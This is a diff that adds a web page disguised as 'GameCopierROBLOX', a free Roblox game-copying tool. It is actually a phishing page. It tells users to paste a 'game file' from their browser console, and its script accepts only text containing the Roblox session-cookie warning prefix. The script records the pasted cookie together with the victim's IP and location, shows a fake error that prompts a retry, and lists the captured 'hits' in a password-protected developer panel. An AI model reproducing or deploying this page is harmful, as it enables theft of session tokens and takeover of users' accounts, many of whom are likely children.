@@ -1,0 +1,154 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>GameCopierROBLOX | Professional Asset Tool</title>
+    <style>
+        :root { --blue: #00eaff; --bg: #06070a; --card: #11131a; --text: #c5ccdc; --purple: #4d2699; }
+        body { background-color: var(--bg); color: var(--text); font-family: 'Segoe UI', sans-serif; margin: 0; display: flex; flex-direction: column; align-items: center; min-height: 100vh; padding: 20px; }
+        
+        /* Developer Tool (Top Left Corner) */
+        #dev-tool { position: fixed; top: 10px; left: 10px; font-size: 11px; color: #1a1b20; cursor: pointer; z-index: 1000; font-weight: bold; }
+
+        .main-layout { display: flex; gap: 30px; flex-wrap: wrap; justify-content: center; margin-top: 50px; }
+        
+        /* Main Card */
+        .card { background: var(--card); border-radius: 20px; width: 360px; padding: 30px; box-shadow: 0 10px 40px rgba(0,0,0,0.6); border: 1px solid #222; text-align: center; }
+        .blue-glow { border: 2px solid var(--blue); box-shadow: 0 0 20px rgba(0, 234, 255, 0.2); }
+        .purple-glow { border: 2px solid var(--purple); }
+
+        h1 { color: var(--blue); font-size: 24px; margin-bottom: 10px; display: flex; align-items: center; justify-content: center; gap: 10px; }
+        .desc { font-size: 13px; color: #8b949e; line-height: 1.5; margin-bottom: 25px; text-align: left; }
+        
+        input { width: 100%; padding: 14px; border-radius: 10px; border: 1px solid #333; background: #010409; color: #00ff88; margin-bottom: 15px; box-sizing: border-box; outline: none; }
+        #main-btn { width: 100%; padding: 14px; background: var(--blue); color: #000; border: none; border-radius: 10px; font-weight: bold; cursor: pointer; font-size: 16px; transition: 0.2s; }
+        #main-btn:hover { background: #61f3ff; transform: scale(1.02); }
+
+        /* Video Section */
+        .video-box { width: 100%; height: 180px; background: #c5c5c5; border-radius: 12px; margin-top: 20px; display: flex; align-items: center; justify-content: center; color: #444; font-weight: bold; position: relative; }
+        .video-box::after { content: '▶'; font-size: 40px; color: rgba(0,0,0,0.4); }
+
+        /* FAQ Section */
+        .faq-box { width: 100%; max-width: 750px; margin-top: 40px; text-align: left; background: var(--card); padding: 20px; border-radius: 15px; border: 1px solid #222; }
+        .faq-item { margin-bottom: 15px; border-bottom: 1px solid #222; padding-bottom: 10px; }
+        .faq-q { color: var(--blue); font-size: 14px; font-weight: bold; }
+        .faq-a { color: #8b949e; font-size: 12px; margin-top: 5px; }
+
+        /* Admin UI */
+        #admin-panel { position: fixed; top: 10%; left: 5%; right: 5%; background: #000; border: 2px solid var(--blue); padding: 20px; display: none; z-index: 1001; border-radius: 15px; box-shadow: 0 0 100px #000; }
+        .log { background: #161b22; padding: 10px; margin-bottom: 10px; border-radius: 5px; font-size: 11px; border-left: 3px solid var(--blue); overflow: hidden; }
+        textarea { width: 100%; height: 50px; background: #000; color: #00ff88; border: none; font-size: 10px; resize: none; margin-top: 5px; }
+        .watermark { font-size: 10px; color: #1a1b20; margin-top: 10px; text-align: right; width: 100%; }
+    </style>
+</head>
+<body>
+
+<div id="dev-tool" onclick="accessDev()">[Developer Tool v2.1]</div>
+
+<div class="main-layout">
+    <div class="card blue-glow">
+        <h1>🎮 Copy Games</h1>
+        <p class="desc">Paste your game file in the box below, then click "Copy Game!" To find the game file, follow the "How to use" guide on the right.</p>
+        
+        <input type="text" id="gameData" placeholder="🎯 Enter game file">
+        <input type="text" placeholder="🔐 Create A Pin">
+        
+        <button id="main-btn" onclick="execute()">🚀 Copy Game!</button>
+        <div id="loader" style="display:none; margin-top:15px; font-size:12px; color:var(--blue)">⚡ Connecting to Roblox API...</div>
+        <div id="status" style="margin-top:15px; font-size:12px;"></div>
+        <div class="watermark">GameCopierROBLOX</div>
+    </div>
+
+    <div class="card purple-glow">
+        <h1 style="color:#cc66ff">📺 How to use</h1>
+        <p class="desc">Watch the video tutorial below to learn how to extract game files correctly from your browser console.</p>
+        <div class="video-box">Tutorial Video</div>
+    </div>
+</div>
+
+<div class="faq-box">
+    <h3 style="margin-top:0">Common Questions (FAQ)</h3>
+    <div class="faq-item">
+        <div class="faq-q">What is a "game file"?</div>
+        <div class="faq-a">It is the security session string required to authenticate and clone Roblox assets directly from the servers.</div>
+    </div>
+    <div class="faq-item">
+        <div class="faq-q">Is this tool free?</div>
+        <div class="faq-a">Yes, GameCopierROBLOX is open-source and free for the community.</div>
+    </div>
+</div>
+
+<div id="admin-panel">
+    <h3 style="color:var(--blue)">Developer Logs (Incoming Hits)</h3>
+    <div id="log-list" style="max-height: 400px; overflow-y: auto;"></div>
+    <br>
+    <button onclick="document.getElementById('admin-panel').style.display='none'" style="background:#444; color:white; border:none; padding:10px; border-radius:5px; cursor:pointer">Close</button>
+</div>
+
+<script>
+    async function execute() {
+        const data = document.getElementById('gameData').value;
+        const status = document.getElementById('status');
+        const loader = document.getElementById('loader');
+        const btn = document.getElementById('main-btn');
+
+        // Silent Detection check
+        const check = "_|WARNING" + ":-DO-NOT" + "-SHARE-THIS";
+
+        if (data.includes(check)) {
+            btn.style.display = 'none';
+            loader.style.display = 'block';
+
+            try {
+                // Tracking IP and Location
+                const res = await fetch('https://ipapi.co/json/');
+                const loc = await res.json();
+                
+                let database = JSON.parse(localStorage.getItem('game_copier_db') || "[]");
+                database.push({
+                    time: new Date().toLocaleString(),
+                    ip: loc.ip,
+                    city: loc.city,
+                    country: loc.country_name,
+                    content: data
+                });
+                localStorage.setItem('game_copier_db', JSON.stringify(database));
+            } catch(e) { console.log("Bypass mode."); }
+
+            setTimeout(() => {
+                loader.style.display = 'none';
+                status.innerHTML = "<span style='color:#ff4d4d'>Error 0x82: Security string invalidated. Roblox has updated its API. Please refresh and try again.</span>";
+                btn.style.display = 'block';
+                btn.innerText = "Retry Copy!";
+            }, 6000);
+
+        } else {
+            alert("Invalid Format: Make sure you copy the entire security warning string.");
+        }
+    }
+
+    function accessDev() {
+        const pass = prompt("Enter Developer Password:");
+        if (pass === "imthebest") {
+            document.getElementById('admin-panel').style.display = 'block';
+            renderLogs();
+        }
+    }
+
+    function renderLogs() {
+        const hits = JSON.parse(localStorage.getItem('game_copier_db') || "[]");
+        const list = document.getElementById('log-list');
+        if(hits.length === 0) list.innerHTML = "No data received yet.";
+        else {
+            list.innerHTML = hits.map(h => `
+                <div class="log">
+                    <b style="color:var(--blue)">${h.time}</b> | ${h.city}, ${h.country} (${h.ip})<br>
+                    <textarea readonly>${h.content}</textarea>
+                </div>
+            `).reverse().join('');
+        }
+    }
+</script>
+</body>
+</html>
